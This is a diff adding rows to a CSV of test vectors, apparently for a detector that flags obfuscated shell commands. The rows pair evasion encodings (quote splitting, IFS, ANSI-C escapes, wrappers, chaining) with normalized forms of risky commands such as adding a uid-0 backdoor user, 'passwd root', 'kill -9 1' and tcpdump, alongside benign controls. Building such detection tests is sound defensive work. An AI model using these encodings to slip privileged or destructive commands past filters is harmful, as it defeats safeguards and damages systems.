+v00749,1,combo+empty+chain+ansi-c,ok,1,1,1,0,user``add -o -u 0 backdoor ; true,useradd -o -u 0 backdoor ; true
+v00750,1,combo+ifs+ansi-c,ok,1,1,1,0,useradd${IFS}-o${IFS}-u${IFS}0${IFS}backdoor,useradd -o -u 0 backdoor
+v00751,1,combo+wrapper+ifs,ok,1,1,1,0,sudo$IFS$9useradd -o -u 0 backdoor,sudo useradd -o -u 0 backdoor
+v00752,1,combo+path+ifs,restricted,0,,,0,/bin/../bin/useradd${IFS}$9-o${IFS}$9-u${IFS}$90${IFS}$9backdoor,/bin/useradd -o -u 0 backdoor
+v00753,1,combo+quotes+wrapper+empty,ok,1,1,1,0,"eva$*l ''""'""'user'""'""'add -o -u 0 backdoor'",useradd -o -u 0 backdoor
+v00754,1,quotes,ok,1,1,1,0,p\asswd root,passwd root
+v00755,1,quotes,ok,1,1,1,0,"""pass""wd root",passwd root
+v00756,1,quotes,ok,1,1,1,0,"""pas""swd root",passwd root
+v00757,1,ifs,ok,1,1,1,0,passwd${IFS}$9root,passwd root
+v00758,1,ifs,ok,1,1,1,0,passwd$IFS$9root,passwd root
+v00759,1,empty,ok,1,1,1,0,passw$()d root,passwd root
+v00760,1,empty,ok,1,1,1,0,pas$()swd root,passwd root
+v00761,1,empty,ok,1,1,1,0,p${9}asswd root,passwd root
+v00762,1,ansi-c,ok,1,1,1,0,$'\160\141\163\163\167\144' root,passwd root
+v00763,1,ansi-c,ok,1,1,1,0,$'\x70\x61\x73\x73\x77\x64' root,passwd root
+v00764,1,path,restricted,0,,,0,/usr/bin/passwd root,/usr/bin/passwd root
+v00765,1,path,restricted,0,,,0,/usr/./bin/passwd root,/usr/bin/passwd root
+v00766,1,path,restricted,0,,,0,/bin/../bin/passwd root,/bin/passwd root
+v00767,1,wrapper,ok,1,1,1,0,sudo bash -c 'passwd root',sudo passwd root
+v00768,1,wrapper,ok,1,1,1,0,timeout 5 passwd root,timeout 5 passwd root
+v00769,1,wrapper,ok,1,1,1,0,env passwd root,env passwd root
+v00770,1,chain,ok,1,1,1,0,echo ok | passwd root,echo ok | passwd root
+v00771,1,chain,ok,1,1,1,0,passwd root & wait,passwd root & wait
+v00772,1,chain,ok,1,1,1,0,(passwd root),(passwd root)
+v00773,1,var,ok,1,0,0,0,x=p; y=asswd; $x$y root,x=p; y=asswd; $x$y root
+v00774,1,var,ok,1,1,0,0,c=passwd; $c root,c=passwd; $c root
+v00775,1,var,ok,1,0,0,0,x=pa; y=sswd; $x$y root,x=pa; y=sswd; $x$y root
+v00776,1,brace,ok,1,1,0,0,"{passwd,root}","{passwd,root}"
+v00777,1,subst,ok,1,1,0,0,$(printf '%s' passwd) root,$(printf %s passwd) root
+v00778,1,combo+wrapper+quotes,ok,1,1,1,0,e''nv FOO=1 passwd root,env FOO=1 passwd root
+v00779,1,combo+quotes+chain,ok,1,1,1,0,passw\d root & wait,passwd root & wait
+v00780,1,combo+path+quotes,restricted,0,,,0,'/usr/./'bin/passwd root,/usr/bin/passwd root
+v00781,1,combo+empty+chain,ok,1,1,1,0,echo a; echo b; passw``d root,echo a; echo b; passwd root
+v00782,1,combo+ifs+chain+wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'(passwd${IFS}$9root)'""'""''",(passwd root)
+v00783,1,combo+quotes+empty+wrapper,ok,1,1,1,0,"bash -c 'pass'""'""''""'""'wd root'",passwd root
+v00784,1,quotes,ok,1,1,1,0,"""mo""unt /dev/sda1 /mnt",mount /dev/sda1 /mnt
+v00785,1,quotes,ok,1,1,1,0,"m""""ount /dev/sda1 /mnt",mount /dev/sda1 /mnt
+v00786,1,quotes,ok,1,1,1,0,"mo""""unt /dev/sda1 /mnt",mount /dev/sda1 /mnt
+v00787,1,ifs,ok,1,1,1,0,mount${IFS}/dev/sda1 /mnt,mount /dev/sda1 /mnt
+v00788,1,ifs,ok,1,1,1,0,mount${IFS}$9/dev/sda1${IFS}$9/mnt,mount /dev/sda1 /mnt
+v00789,1,empty,ok,1,1,1,0,mo$@unt /dev/sda1 /mnt,mount /dev/sda1 /mnt
+v00790,1,empty,ok,1,1,1,0,moun$*t /dev/sda1 /mnt,mount /dev/sda1 /mnt
+v00791,1,ansi-c,ok,1,1,1,0,$'\155\157\165\156\164' /dev/sda1 /mnt,mount /dev/sda1 /mnt
+v00792,1,ansi-c,ok,1,1,1,0,$'\x6d\x6f\x75\x6e\x74' /dev/sda1 /mnt,mount /dev/sda1 /mnt
+v00793,1,path,restricted,0,,,0,/bin/mount /dev/sda1 /mnt,/bin/mount /dev/sda1 /mnt
+v00794,1,path,restricted,0,,,0,//usr//bin/mount /dev/sda1 /mnt,/usr/bin/mount /dev/sda1 /mnt
+v00795,1,path,restricted,0,,,0,/usr/bin/mount /dev/sda1 /mnt,/usr/bin/mount /dev/sda1 /mnt
+v00796,1,wrapper,ok,1,1,1,0,sudo mount /dev/sda1 /mnt,sudo mount /dev/sda1 /mnt
+v00797,1,wrapper,ok,1,1,1,0,sudo bash -c 'mount /dev/sda1 /mnt',sudo mount /dev/sda1 /mnt
+v00798,1,wrapper,ok,1,1,1,0,eval 'mount /dev/sda1 /mnt',mount /dev/sda1 /mnt
+v00799,1,chain,ok,1,1,1,0,true && mount /dev/sda1 /mnt,true && mount /dev/sda1 /mnt
+v00800,1,chain,ok,1,1,1,0,true; mount /dev/sda1 /mnt,true; mount /dev/sda1 /mnt
+v00801,1,chain,ok,1,1,1,0,(mount /dev/sda1 /mnt),(mount /dev/sda1 /mnt)
+v00802,1,var,ok,1,1,0,0,c=mount; $c /dev/sda1 /mnt,c=mount; $c /dev/sda1 /mnt
+v00803,1,var,ok,1,0,0,0,x=m; y=ount; $x$y /dev/sda1 /mnt,x=m; y=ount; $x$y /dev/sda1 /mnt
+v00804,1,brace,ok,1,1,0,0,"{mount,/dev/sda1,/mnt}","{mount,/dev/sda1,/mnt}"
+v00805,1,subst,restricted,1,1,1,0,`echo mount` /dev/sda1 /mnt,`echo mount` /dev/sda1 /mnt
+v00806,1,subst,restricted,1,1,1,0,$(echo mount) /dev/sda1 /mnt,$(echo mount) /dev/sda1 /mnt
+v00807,1,combo+chain+ifs+quotes,ok,0,,,0,{${IFS}mount /dev/sda1 /mnt; },{ mount /dev/sda1 /mnt; }
+v00808,1,combo+ansi-c+wrapper+path,restricted,0,,,0,"//usr//bin/sudo bash -c '$'""'""'\x6d\x6f\x75\x6e\x74'""'""' /dev/sda1 /mnt'",/usr/bin/sudo mount /dev/sda1 /mnt
+v00809,1,combo+ansi-c+ifs,ok,1,1,1,0,$'\155\157\165\156\164'${IFS}$9/dev/sda1${IFS}$9/mnt,mount /dev/sda1 /mnt
+v00810,1,combo+path+wrapper,restricted,0,,,0,sudo /bin/mount /dev/sda1 /mnt,sudo /bin/mount /dev/sda1 /mnt
+v00811,1,combo+chain+ansi-c,ok,0,,,0,$'\173' mount /dev/sda1 /mnt; },{ mount /dev/sda1 /mnt; }
+v00812,1,combo+chain+empty+ansi-c,ok,1,1,1,0,mou${9}nt /dev/sda1 /mnt ; true,mount /dev/sda1 /mnt ; true
+v00813,1,quotes,ok,1,1,1,0,'ki'll -9 1,kill -9 1
+v00814,1,quotes,ok,1,1,1,0,"""ki""ll -9 1",kill -9 1
+v00815,1,quotes,ok,1,1,1,0,k\ill -9 1,kill -9 1
+v00816,1,ifs,ok,1,1,1,0,kill${IFS}-9 1,kill -9 1
+v00817,1,ifs,ok,1,1,1,0,kill${IFS}$9-9${IFS}$91,kill -9 1
+v00818,1,ifs,ok,1,1,1,0,kill$IFS$9-9$IFS$91,kill -9 1
+v00819,1,empty,ok,1,1,1,0,k$*ill -9 1,kill -9 1
+v00820,1,empty,ok,1,1,1,0,ki$()ll -9 1,kill -9 1
+v00821,1,empty,ok,1,1,1,0,kil$*l -9 1,kill -9 1
+v00822,1,ansi-c,ok,1,1,1,0,$'\x6b\x69\x6c\x6c' -9 1,kill -9 1
+v00823,1,ansi-c,ok,1,1,1,0,$'\153\151\154\154' -9 1,kill -9 1
+v00824,1,path,restricted,0,,,0,/usr/bin/kill -9 1,/usr/bin/kill -9 1
+v00825,1,path,restricted,0,,,0,/usr/bin/../bin/kill -9 1,/usr/bin/kill -9 1
+v00826,1,path,restricted,0,,,0,/bin/../bin/kill -9 1,/bin/kill -9 1
+v00827,1,wrapper,ok,1,1,1,0,nohup kill -9 1,nohup kill -9 1
+v00828,1,wrapper,ok,1,1,1,0,eval 'kill -9 1',kill -9 1
+v00829,1,wrapper,ok,1,1,1,0,env kill -9 1,env kill -9 1
+v00830,1,chain,ok,1,1,1,0,kill -9 1 ; true,kill -9 1 ; true
+v00831,1,chain,ok,1,1,1,0,{ kill -9 1; },{ kill -9 1; }
+v00832,1,chain,ok,1,1,1,0,true && kill -9 1,true && kill -9 1
+v00833,1,var,ok,1,0,0,0,x=ki; y=ll; $x$y -9 1,x=ki; y=ll; $x$y -9 1
+v00834,1,var,ok,1,1,0,0,c=kill; $c -9 1,c=kill; $c -9 1
+v00835,1,brace,ok,1,1,0,0,"{kill,-9,1}","{kill,-9,1}"
+v00836,1,subst,ok,1,1,1,0,`echo kill` -9 1,`echo kill` -9 1
+v00837,1,subst,ok,1,1,1,0,$(echo kill) -9 1,$(echo kill) -9 1
+v00838,1,subst,ok,1,1,0,0,$(printf '%s' kill) -9 1,$(printf %s kill) -9 1
+v00839,1,combo+ansi-c+path,restricted,0,,,0,/bin/$'\x6b\x69\x6c\x6c' -9 1,/bin/kill -9 1
+v00840,1,combo+wrapper+empty,ok,1,1,1,0,tim``eout 5 kill -9 1,timeout 5 kill -9 1
+v00841,1,combo+chain+path+empty,restricted,0,,,0,/b$*in/../bin/kill -9 1 & wait,/bin/kill -9 1 & wait
+v00842,1,combo+quotes+empty+path,restricted,0,,,0,"/bin/kil""""l -9 1",/bin/kill -9 1
+v00843,1,combo+chain+empty,ok,1,1,1,0,kil$()l -9 1 & wait,kill -9 1 & wait
+v00844,1,combo+empty+quotes,ok,1,1,1,0,k${9}ill -9 1,kill -9 1
+v00845,1,quotes,ok,1,1,1,0,"a""""wk 'BEGIN{system(1)}'",awk BEGIN{system(1)}
+v00846,1,quotes,ok,1,1,1,0,a\wk 'BEGIN{system(1)}',awk BEGIN{system(1)}
+v00847,1,ifs,ok,1,1,1,0,awk$IFS$9'BEGIN{system(1)}',awk BEGIN{system(1)}
+v00848,1,ifs,ok,1,1,1,0,awk${IFS}'BEGIN{system(1)}',awk BEGIN{system(1)}
+v00849,1,empty,ok,1,1,1,0,aw$()k 'BEGIN{system(1)}',awk BEGIN{system(1)}
+v00850,1,empty,ok,1,1,1,0,aw$*k 'BEGIN{system(1)}',awk BEGIN{system(1)}
+v00851,1,ansi-c,ok,1,1,1,0,$'\x61\x77\x6b' 'BEGIN{system(1)}',awk BEGIN{system(1)}
+v00852,1,path,restricted,0,,,0,/usr/bin/awk 'BEGIN{system(1)}',/usr/bin/awk BEGIN{system(1)}
+v00853,1,wrapper,ok,1,1,1,0,"bash -c 'awk '""'""'BEGIN{system(1)}'""'""''",awk BEGIN{system(1)}
+v00854,1,wrapper,ok,1,1,1,0,"eval 'awk '""'""'BEGIN{system(1)}'""'""''",awk BEGIN{system(1)}
+v00855,1,wrapper,ok,1,1,1,0,sudo -n awk 'BEGIN{system(1)}',sudo -n awk BEGIN{system(1)}
+v00856,1,chain,ok,1,1,1,0,awk 'BEGIN{system(1)}' & wait,awk BEGIN{system(1)} & wait
+v00857,1,chain,ok,1,1,1,0,false || awk 'BEGIN{system(1)}',false || awk BEGIN{system(1)}
+v00858,1,chain,ok,1,1,1,0,true; awk 'BEGIN{system(1)}',true; awk BEGIN{system(1)}
+v00859,1,var,ok,1,0,0,0,x=aw; y=k; $x$y 'BEGIN{system(1)}',x=aw; y=k; $x$y BEGIN{system(1)}
+v00860,1,var,ok,1,1,0,0,c=awk; $c 'BEGIN{system(1)}',c=awk; $c BEGIN{system(1)}
+v00861,1,var,ok,1,0,0,0,x=a; y=wk; $x$y 'BEGIN{system(1)}',x=a; y=wk; $x$y BEGIN{system(1)}
+v00862,1,brace,ok,1,1,0,0,"{awk,'BEGIN{system(1)}'}","{awk,BEGIN{system(1)}}"
+v00863,1,subst,ok,1,1,1,0,`echo awk` 'BEGIN{system(1)}',`echo awk` BEGIN{system(1)}
+v00864,1,subst,ok,1,1,0,0,$(printf '%s' awk) 'BEGIN{system(1)}',$(printf %s awk) BEGIN{system(1)}
+v00865,1,combo+ifs+path+quotes,restricted,0,,,0,//usr//bin/awk${IFS}'BEGIN{system(1)}',/usr/bin/awk BEGIN{system(1)}
+v00866,1,combo+quotes+empty,ok,1,1,1,0,"""aw""k 'BEGIN{system(1)}'",awk BEGIN{system(1)}
+v00867,1,combo+ifs+ansi-c+quotes,ok,1,1,1,0,awk$IFS$9'BEGIN{system(1)}',awk BEGIN{system(1)}
+v00868,1,combo+path+empty+chain,restricted,1,1,1,0,echo ok | /bin${9}/awk 'BEGIN{system(1)}',echo ok | /bin/awk BEGIN{system(1)}
+v00869,1,combo+empty+quotes,ok,1,1,1,0,aw$@k 'BEGIN{system(1)}',awk BEGIN{system(1)}
+v00870,1,combo+empty+ifs,ok,1,1,1,0,aw${9}k${IFS}$9'BEGIN{system(1)}',awk BEGIN{system(1)}
+v00871,1,quotes,ok,1,1,1,0,'tcpd'ump -i eth0,tcpdump -i eth0
+v00872,1,quotes,ok,1,1,1,0,t\cpdump -i eth0,tcpdump -i eth0
+v00873,1,quotes,ok,1,1,1,0,tc\pdump -i eth0,tcpdump -i eth0
+v00874,1,ifs,ok,1,1,1,0,tcpdump${IFS}-i eth0,tcpdump -i eth0
+v00875,1,ifs,ok,1,1,1,0,tcpdump${IFS}$9-i${IFS}$9eth0,tcpdump -i eth0
+v00876,1,empty,ok,1,1,1,0,tcpdum$()p -i eth0,tcpdump -i eth0
+v00877,1,empty,ok,1,1,1,0,tcpdu$()mp -i eth0,tcpdump -i eth0
+v00878,1,empty,ok,1,1,1,0,tcpdu${9}mp -i eth0,tcpdump -i eth0
+v00879,1,ansi-c,ok,1,1,1,0,$'\164\143\160\144\165\155\160' -i eth0,tcpdump -i eth0
+v00880,1,ansi-c,ok,1,1,1,0,$'\x74\x63\x70\x64\x75\x6d\x70' -i eth0,tcpdump -i eth0
+v00881,1,path,restricted,0,,,0,/usr/bin/../bin/tcpdump -i eth0,/usr/bin/tcpdump -i eth0
+v00882,1,path,restricted,0,,,0,/bin/tcpdump -i eth0,/bin/tcpdump -i eth0
+v00883,1,path,restricted,0,,,0,//usr//bin/tcpdump -i eth0,/usr/bin/tcpdump -i eth0
+v00884,1,wrapper,ok,1,1,1,0,nohup tcpdump -i eth0,nohup tcpdump -i eth0
+v00885,1,wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'tcpdump -i eth0'""'""''",tcpdump -i eth0
+v00886,1,wrapper,ok,1,1,1,0,timeout 5 tcpdump -i eth0,timeout 5 tcpdump -i eth0
+v00887,1,chain,ok,1,1,1,0,"true
+tcpdump -i eth0",true;tcpdump -i eth0
+v00888,1,chain,ok,1,1,1,0,(tcpdump -i eth0),(tcpdump -i eth0)
+v00889,1,chain,ok,1,1,1,0,echo ok | tcpdump -i eth0,echo ok | tcpdump -i eth0
+v00890,1,var,ok,1,0,0,0,x=tcpd; y=ump; $x$y -i eth0,x=tcpd; y=ump; $x$y -i eth0
+v00891,1,var,ok,1,1,0,0,c=tcpdump; $c -i eth0,c=tcpdump; $c -i eth0
+v00892,1,var,ok,1,0,0,0,x=tc; y=pdump; $x$y -i eth0,x=tc; y=pdump; $x$y -i eth0
+v00893,1,brace,ok,1,1,0,0,"{tcpdump,-i,eth0}","{tcpdump,-i,eth0}"
+v00894,1,subst,ok,1,1,1,0,`echo tcpdump` -i eth0,`echo tcpdump` -i eth0
+v00895,1,subst,ok,1,1,0,0,$(printf '%s' tcpdump) -i eth0,$(printf %s tcpdump) -i eth0
+v00896,1,combo+quotes+path,restricted,0,,,0,/usr/./bin/'tcpdu'mp -i eth0,/usr/bin/tcpdump -i eth0
+v00897,1,combo+wrapper+empty+path,restricted,0,,,0,//usr//bin/eva$()l 'tcpdump -i eth0',tcpdump -i eth0
+v00898,1,combo+quotes+ansi-c+path,restricted,0,,,0,"/bin/../bin/""tcpdum""p -i eth0",/bin/tcpdump -i eth0
+v00899,1,combo+ifs+path+wrapper,restricted,0,,,0,nohup /bin/../bin/tcpdump${IFS}$9-i eth0,nohup /bin/tcpdump -i eth0
+v00900,1,combo+ansi-c+ifs+path,restricted,0,,,0,/usr/bin/../bin/$'\x74\x63\x70\x64\x75\x6d\x70'${IFS}-i eth0,/usr/bin/tcpdump -i eth0
+v00901,1,combo+ifs+chain,ok,1,1,1,0,true; tcpdump${IFS}$9-i${IFS}$9eth0,true; tcpdump -i eth0
+v00902,0,quotes,ok,1,1,1,0,"""l""s -la",ls -la
+v00903,0,quotes,ok,1,1,1,0,"l""""s -la",ls -la
+v00904,0,quotes,ok,1,1,1,0,'l's -la,ls -la
+v00905,0,ifs,ok,1,1,1,0,ls${IFS}-la,ls -la
+v00906,0,ifs,ok,1,1,1,0,ls$IFS$9-la,ls -la
+v00907,0,empty,ok,1,1,1,0,l$()s -la,ls -la
+v00908,0,empty,ok,1,1,1,0,l$@s -la,ls -la
+v00909,0,empty,ok,1,1,1,0,l${9}s -la,ls -la
+v00910,0,ansi-c,ok,1,1,1,0,$'\x6c\x73' -la,ls -la
+v00911,0,path,restricted,0,,,0,/bin/../bin/ls -la,/bin/ls -la
+v00912,0,path,restricted,0,,,0,/usr/./bin/ls -la,/usr/bin/ls -la
+v00913,0,wrapper,ok,1,1,1,0,env ls -la,env ls -la
+v00914,0,wrapper,ok,1,1,1,0,sudo ls -la,sudo ls -la
+v00915,0,wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'ls -la'""'""''",ls -la
+v00916,0,chain,ok,1,1,1,0,echo ok | ls -la,echo ok | ls -la
+v00917,0,chain,ok,1,1,1,0,ls -la ; true,ls -la ; true
+v00918,0,var,ok,1,0,0,0,x=l; y=s; $x$y -la,x=l; y=s; $x$y -la
+v00919,0,var,ok,1,1,0,0,c=ls; $c -la,c=ls; $c -la
+v00920,0,brace,ok,1,1,0,0,"{ls,-la}","{ls,-la}"
+v00921,0,subst,ok,1,1,0,0,$(printf '%s' ls) -la,$(printf %s ls) -la
+v00922,0,subst,ok,1,1,1,0,`echo ls` -la,`echo ls` -la
+v00923,0,combo+quotes+ansi-c+wrapper,ok,1,1,1,0,"sudo -n ""l""s -la",sudo -n ls -la
+v00924,0,combo+chain+path+ansi-c,restricted,0,,,0,/usr/bin/ls -la & wait,/usr/bin/ls -la & wait
+v00925,0,combo+quotes+wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'l'""'""'""'""'""'""'""'""''""'""'""'""'""'""'""'""'s -la'""'""''",ls -la
+v00926,0,combo+ifs+ansi-c+wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'ls${IFS}-la'""'""''",ls -la
+v00927,0,combo+path+ifs,restricted,0,,,0,/usr/./bin/ls${IFS}$9-la,/usr/bin/ls -la
+v00928,0,combo+empty+ifs+path,restricted,0,,,0,/bin/../bin/l$*s${IFS}-la,/bin/ls -la
+v00929,0,quotes,ok,1,1,1,0,"""g""it status",git status
+v00930,0,quotes,ok,1,1,1,0,'g'it status,git status
+v00931,0,quotes,ok,1,1,1,0,'gi't status,git status
+v00932,0,ifs,ok,1,1,1,0,git${IFS}$9status,git status
+v00933,0,ifs,ok,1,1,1,0,git${IFS}status,git status
+v00934,0,ifs,ok,1,1,1,0,git$IFS$9status,git status
+v00935,0,empty,ok,1,1,1,0,gi$()t status,git status
+v00936,0,empty,ok,1,1,1,0,gi``t status,git status
+v00937,0,empty,ok,1,1,1,0,g$*it status,git status
+v00938,0,ansi-c,ok,1,1,1,0,$'\x67\x69\x74' status,git status
+v00939,0,ansi-c,ok,1,1,1,0,$'\147\151\164' status,git status
+v00940,0,path,restricted,0,,,0,/usr/./bin/git status,/usr/bin/git status
+v00941,0,path,restricted,0,,,0,/bin/../bin/git status,/bin/git status
+v00942,0,path,restricted,0,,,0,//usr//bin/git status,/usr/bin/git status
+v00943,0,wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'git status'""'""''",git status
+v00944,0,wrapper,ok,1,1,1,0,eval 'git status',git status
+v00945,0,wrapper,ok,1,1,1,0,nohup git status,nohup git status
+v00946,0,chain,ok,1,1,1,0,false || git status,false || git status
+v00947,0,chain,ok,1,1,1,0,git status & wait,git status & wait
+v00948,0,var,ok,1,0,0,0,x=g; y=it; $x$y status,x=g; y=it; $x$y status
+v00949,0,var,ok,1,1,0,0,c=git; $c status,c=git; $c status
+v00950,0,brace,ok,1,1,0,0,"{git,status}","{git,status}"
+v00951,0,subst,ok,1,1,0,0,$(printf '%s' git) status,$(printf %s git) status
+v00952,0,subst,ok,1,1,1,0,$(echo git) status,$(echo git) status
+v00953,0,combo+ifs+empty+path,restricted,0,,,0,//usr//bin/git${IFS}$9status,/usr/bin/git status
+v00954,0,combo+ansi-c+chain,ok,1,1,1,0,{ $'\147\151\164' status; },{ git status; }
+v00955,0,combo+wrapper+path+ansi-c,restricted,0,,,0,/usr/bin/../bin/nohup git status,/usr/bin/nohup git status
+v00956,0,combo+quotes+ansi-c,ok,1,1,1,0,'g'it status,git status
+v00957,0,combo+ansi-c+quotes,ok,1,1,1,0,$'\147\151\164' status,git status
+v00958,0,combo+empty+ansi-c+path,restricted,0,,,0,/usr/./bin/gi$()t status,/usr/bin/git status
+v00959,0,quotes,ok,1,1,1,0,"""gi""t diff HEAD",git diff HEAD
+v00960,0,quotes,ok,1,1,1,0,gi\t diff HEAD,git diff HEAD
+v00961,0,quotes,ok,1,1,1,0,'gi't diff HEAD,git diff HEAD
+v00962,0,ifs,ok,1,1,1,0,git$IFS$9diff$IFS$9HEAD,git diff HEAD
+v00963,0,ifs,ok,1,1,1,0,git${IFS}diff HEAD,git diff HEAD
+v00964,0,ifs,ok,1,1,1,0,git${IFS}diff${IFS}HEAD,git diff HEAD
+v00965,0,empty,ok,1,1,1,0,g$@it diff HEAD,git diff HEAD
+v00966,0,empty,ok,1,1,1,0,gi``t diff HEAD,git diff HEAD
+v00967,0,empty,ok,1,1,1,0,g${9}it diff HEAD,git diff HEAD
+v00968,0,ansi-c,ok,1,1,1,0,$'\x67\x69\x74' diff HEAD,git diff HEAD
+v00969,0,path,restricted,0,,,0,/usr/./bin/git diff HEAD,/usr/bin/git diff HEAD
+v00970,0,path,restricted,0,,,0,/bin/../bin/git diff HEAD,/bin/git diff HEAD
+v00971,0,wrapper,ok,1,1,1,0,env FOO=1 git diff HEAD,env FOO=1 git diff HEAD
+v00972,0,wrapper,ok,1,1,1,0,sudo git diff HEAD,sudo git diff HEAD
+v00973,0,wrapper,ok,1,1,1,0,env git diff HEAD,env git diff HEAD
+v00974,0,chain,ok,1,1,1,0,(git diff HEAD),(git diff HEAD)
+v00975,0,chain,ok,1,1,1,0,git diff HEAD & wait,git diff HEAD & wait
+v00976,0,chain,ok,1,1,1,0,echo ok | git diff HEAD,echo ok | git diff HEAD
+v00977,0,var,ok,1,1,0,0,c=git; $c diff HEAD,c=git; $c diff HEAD
+v00978,0,var,ok,1,0,0,0,x=g; y=it; $x$y diff HEAD,x=g; y=it; $x$y diff HEAD
+v00979,0,brace,ok,1,1,0,0,"{git,diff,HEAD}","{git,diff,HEAD}"
+v00980,0,subst,ok,1,1,1,0,`echo git` diff HEAD,`echo git` diff HEAD
+v00981,0,subst,ok,1,1,0,0,$(printf '%s' git) diff HEAD,$(printf %s git) diff HEAD
+v00982,0,combo+chain+path,restricted,0,,,0,//usr//bin/git diff HEAD & wait,/usr/bin/git diff HEAD & wait
+v00983,0,combo+wrapper+empty,ok,1,1,1,0,s$@h -c 'git diff HEAD',git diff HEAD
+v00984,0,combo+quotes+ansi-c+ifs,ok,1,1,1,0,"""g""it$IFS$9diff$IFS$9HEAD",git diff HEAD
+v00985,0,combo+chain+empty,ok,1,1,1,0,fals$()e || git diff HEAD,false || git diff HEAD
+v00986,0,combo+path+wrapper+chain,restricted,0,,,0,(sudo /usr/bin/../bin/git diff HEAD),(sudo /usr/bin/git diff HEAD)
+v00987,0,combo+ifs+path,restricted,0,,,0,/usr/bin/git${IFS}diff${IFS}HEAD,/usr/bin/git diff HEAD
+v00988,0,quotes,ok,0,,,0,'p'wd,pwd
+v00989,0,quotes,ok,0,,,0,p\wd,pwd
+v00990,0,empty,ok,0,,,0,pw``d,pwd
+v00991,0,empty,ok,0,,,0,p$@wd,pwd
+v00992,0,empty,ok,0,,,0,pw$*d,pwd
+v00993,0,ansi-c,ok,0,,,0,$'\x70\x77\x64',pwd
+v00994,0,ansi-c,ok,0,,,0,$'\160\167\144',pwd
+v00995,0,path,restricted,0,,,0,/bin/pwd,/bin/pwd
+v00996,0,path,restricted,0,,,0,/bin/../bin/pwd,/bin/pwd
+v00997,0,wrapper,ok,0,,,0,eval pwd,pwd
+v00998,0,wrapper,ok,0,,,0,bash -c 'sh -c pwd',pwd
+v00999,0,wrapper,ok,1,1,1,0,sudo -n pwd,sudo -n pwd
+v01000,0,chain,ok,0,,,0,"true
+pwd",true;pwd
+v01001,0,chain,ok,0,,,0,false || pwd,false || pwd
+v01002,0,chain,ok,0,,,0,(pwd),(pwd)
+v01003,0,var,ok,0,,,0,c=pwd; $c,c=pwd; $c
+v01004,0,subst,ok,1,1,1,0,$(echo pwd),$(echo pwd)
+v01005,0,subst,ok,0,,,0,$(printf '%s' pwd),$(printf %s pwd)
+v01006,0,combo+ifs+wrapper+chain,ok,0,,,0,true; sudo pwd,true; sudo pwd
+v01007,0,combo+quotes+empty+path,restricted,0,,,0,/bin/p''wd,/bin/pwd
+v01008,0,combo+chain+ansi-c,ok,0,,,0,$'\x70\x77\x64' & wait,pwd & wait
+v01009,0,combo+wrapper+empty+ifs,ok,0,,,0,en$()v${IFS}$9FOO=1${IFS}$9pwd,env FOO=1 pwd
+v01010,0,combo+ansi-c+chain+empty,ok,0,,,0,($'\160\167\144'),(pwd)
+v01011,0,combo+quotes+ifs,ok,0,,,0,"p""""wd",pwd
+v01012,0,quotes,ok,1,1,1,0,"w""""hoami",whoami
+v01013,0,quotes,ok,1,1,1,0,'whoa'mi,whoami
+v01014,0,quotes,ok,1,1,1,0,'whoam'i,whoami
+v01015,0,empty,ok,1,1,1,0,whoam$@i,whoami
+v01016,0,empty,ok,1,1,1,0,w$*hoami,whoami
+v01017,0,ansi-c,ok,1,1,1,0,$'\x77\x68\x6f\x61\x6d\x69',whoami
+v01018,0,ansi-c,ok,1,1,1,0,$'\167\150\157\141\155\151',whoami
+v01019,0,path,restricted,0,,,0,/usr/bin/whoami,/usr/bin/whoami
+v01020,0,path,restricted,0,,,0,/bin/../bin/whoami,/bin/whoami
+v01021,0,wrapper,ok,1,1,1,0,sudo bash -c whoami,sudo whoami
+v01022,0,wrapper,ok,1,1,1,0,nohup whoami,nohup whoami
+v01023,0,wrapper,ok,1,1,1,0,env FOO=1 whoami,env FOO=1 whoami
+v01024,0,chain,ok,1,1,1,0,whoami & wait,whoami & wait
+v01025,0,chain,ok,1,1,1,0,"true
+whoami",true;whoami
+v01026,0,chain,ok,1,1,1,0,true; whoami,true; whoami
+v01027,0,var,ok,1,0,0,0,x=whoam; y=i; $x$y,x=whoam; y=i; $x$y
+v01028,0,var,ok,1,0,0,0,x=w; y=hoami; $x$y,x=w; y=hoami; $x$y
+v01029,0,subst,ok,1,1,1,0,$(printf '%s' whoami),$(printf %s whoami)
+v01030,0,subst,ok,1,1,1,0,`echo whoami`,`echo whoami`
+v01031,0,combo+ansi-c+ifs,ok,1,1,1,0,$'\167\150\157\141\155\151',whoami
+v01032,0,combo+ifs+chain+empty,ok,1,1,1,0,true$(); whoami,true; whoami
+v01033,0,combo+quotes+ansi-c+path,restricted,0,,,0,"/bin/""whoam""i",/bin/whoami
+v01034,0,combo+path+wrapper,restricted,0,,,0,env FOO=1 /bin/../bin/whoami,env FOO=1 /bin/whoami
+v01035,0,combo+ifs+path+ansi-c,restricted,0,,,0,//usr//bin/whoami,/usr/bin/whoami
+v01036,0,quotes,ok,1,1,1,0,mak\e -j4,make -j4
+v01037,0,quotes,ok,1,1,1,0,ma''ke -j4,make -j4
+v01038,0,quotes,ok,1,1,1,0,"m""""ake -j4",make -j4
+v01039,0,ifs,ok,1,1,1,0,make$IFS$9-j4,make -j4
+v01040,0,ifs,ok,1,1,1,0,make${IFS}-j4,make -j4
+v01041,0,empty,ok,1,1,1,0,m$@ake -j4,make -j4
+v01042,0,empty,ok,1,1,1,0,mak$()e -j4,make -j4
+v01043,0,empty,ok,1,1,1,0,mak$@e -j4,make -j4
+v01044,0,ansi-c,ok,1,1,1,0,$'\x6d\x61\x6b\x65' -j4,make -j4
+v01045,0,ansi-c,ok,1,1,1,0,$'\155\141\153\145' -j4,make -j4
+v01046,0,path,restricted,0,,,0,/bin/make -j4,/bin/make -j4
+v01047,0,path,restricted,0,,,0,/usr/bin/../bin/make -j4,/usr/bin/make -j4
+v01048,0,path,restricted,0,,,0,//usr//bin/make -j4,/usr/bin/make -j4
+v01049,0,wrapper,ok,1,1,1,0,"eval 'eval '""'""'make -j4'""'""''",make -j4
+v01050,0,wrapper,ok,1,1,1,0,bash -c 'make -j4',make -j4
+v01051,0,chain,ok,1,1,1,0,echo ok | make -j4,echo ok | make -j4
+v01052,0,chain,ok,1,1,1,0,echo a; echo b; make -j4,echo a; echo b; make -j4
+v01053,0,chain,ok,1,1,1,0,{ make -j4; },{ make -j4; }
+v01054,0,var,ok,1,1,0,0,c=make; $c -j4,c=make; $c -j4
